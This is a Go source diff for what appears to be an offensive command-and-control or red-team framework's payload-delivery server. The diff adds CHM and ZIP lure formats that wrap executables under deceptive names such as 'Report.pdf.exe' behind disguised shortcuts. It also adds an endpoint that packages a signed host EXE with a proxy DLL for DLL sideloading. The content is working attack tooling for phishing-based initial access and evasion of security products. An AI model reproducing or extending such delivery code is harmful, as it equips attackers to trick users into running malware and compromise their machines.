@@ -7,18 +7,20 @@ import (
 	"strings"
 
 	"github.com/gin-gonic/gin"
-	"github.com/r0si/sovereign/internal/payload"
+	"github.com/r0si/zshell/internal/payload"
 )
 
 // handleGenerateDelivery wraps a payload as HTML smuggling, a .url shortcut,
-// a cmd.exe LNK, or a minimal ISO 9660 image.
+// a cmd.exe LNK, a minimal ISO 9660 image, a CHM help archive, a ZIP archive
+// holding a ZIP-icon shortcut + the hidden exe, or a white-plus-black sideload zip.
 func (s *Server) handleGenerateDelivery(c *gin.Context) {
 	var req struct {
-		Format   string `json:"format"` // html, url, lnk, iso
+		Format   string `json:"format"` // html, url, lnk, iso, iso_lnk, chm, zip
 		Filename string `json:"filename"`
 		URL      string `json:"url"`
 		Command  string `json:"command"`
 		DataB64  string `json:"data_b64"`
+		LnkName  string `json:"lnk_name"` // shortcut member for format=zip (default Report.zip.lnk)
 	}
 	if err := c.ShouldBindJSON(&req); err != nil {
 		respondError(c, http.StatusBadRequest, "invalid request")
@@ -99,8 +101,32 @@ func (s *Server) handleGenerateDelivery(c *gin.Context) {
 		out, buildErr = payload.BuildISOWithLNK(lnkName, filename, raw)
 		outName = "Q3.iso"
 		mime = "application/x-iso9660-image"
+	case "chm":
+		raw, err := decodeOptionalB64(req.DataB64)
+		if err != nil {
+			respondError(c, http.StatusBadRequest, "invalid data_b64")
+			return
+		}
+		if filename == "" {
+			filename = "document.pdf.exe"
+		}
+		out, buildErr = payload.BuildCHM("Default.htm", "Help", filename, raw)
+		outName = "help.chm"
+		mime = "application/vnd.ms-htmlhelp"
+	case "zip":
+		raw, err := decodeOptionalB64(req.DataB64)
+		if err != nil {
+			respondError(c, http.StatusBadRequest, "invalid data_b64")
+			return
+		}
+		if filename == "" {
+			filename = "Report.pdf.exe"
+		}
+		out, buildErr = payload.BuildZIPWithLNK(req.LnkName, filename, raw)
+		outName = "Report.zip"
+		mime = "application/zip"
 	default:
-		respondError(c, http.StatusBadRequest, "format must be html, url, lnk, iso, or iso_lnk")
+		respondError(c, http.StatusBadRequest, "format must be html, url, lnk, iso, iso_lnk, chm, or zip")
 		return
 	}
 	if buildErr != nil {
@@ -116,10 +142,60 @@ func (s *Server) handleGenerateDelivery(c *gin.Context) {
 	})
 }
 
+// handleGenerateSideload validates an operator-supplied signed host EXE and a
+// proxy DLL and returns a zip bundle whose proxy is named after one of the
+// host's imports (white-plus-black sideload). Nothing is signed or executed;
+// the host bytes are the operator's own.
+func (s *Server) handleGenerateSideload(c *gin.Context) {
+	var req struct {
+		HostName  string `json:"host_name"`
+		DLLName   string `json:"dll_name"`
+		HostB64   string `json:"host_b64"`
+		ProxyB64  string `json:"proxy_b64"`
+		HostFile  string `json:"host_file"`
+		ProxyFile string `json:"proxy_file"`
+	}
+	if err := c.ShouldBindJSON(&req); err != nil {
+		respondError(c, http.StatusBadRequest, "invalid request")
+		return
+	}
+	hostRaw, herr := base64.StdEncoding.DecodeString(strings.TrimSpace(req.HostB64))
+	if herr != nil || len(hostRaw) == 0 {
+		respondError(c, http.StatusBadRequest, "host_b64 must be base64 of the signed host EXE")
+		return
+	}
+	proxyRaw, perr := base64.StdEncoding.DecodeString(strings.TrimSpace(req.ProxyB64))
+	if perr != nil || len(proxyRaw) == 0 {
+		respondError(c, http.StatusBadRequest, "proxy_b64 must be base64 of the proxy DLL")
+		return
+	}
+	if len(hostRaw) > 64<<20 || len(proxyRaw) > 64<<20 {
+		respondError(c, http.StatusRequestEntityTooLarge, "host or proxy exceeds the 64 MiB limit")
+		return
+	}
+	info, verr := payload.ValidateSideloadPair(hostRaw, proxyRaw, req.HostName, req.DLLName)
+	if verr != nil {
+		respondError(c, http.StatusBadRequest, verr.Error())
+		return
+	}
+	bundle, info, berr := payload.BuildSideloadBundle(hostRaw, proxyRaw, info.HostName, info.DLLName)
+	if berr != nil {
+		respondError(c, http.StatusBadRequest, berr.Error())
+		return
+	}
+	s.LogAuditRecord(c, "generate_sideload", "generate", "", "sideload "+info.BundleName+" dll="+info.DLLName, true, nil)
+	respond(c, gin.H{
+		"bundle_name": info.BundleName,
+		"data":        base64.StdEncoding.EncodeToString(bundle),
+		"size":        len(bundle),
+		"sideload":    info,
+	})
+}
+
 func decodeOptionalB64(s string) ([]byte, error) {
 	s = strings.TrimSpace(s)
 	if s == "" {
-		return []byte("Sovereign"), nil
+		return []byte("Zshell"), nil
 	}
 	return base64.StdEncoding.DecodeString(s)
 }
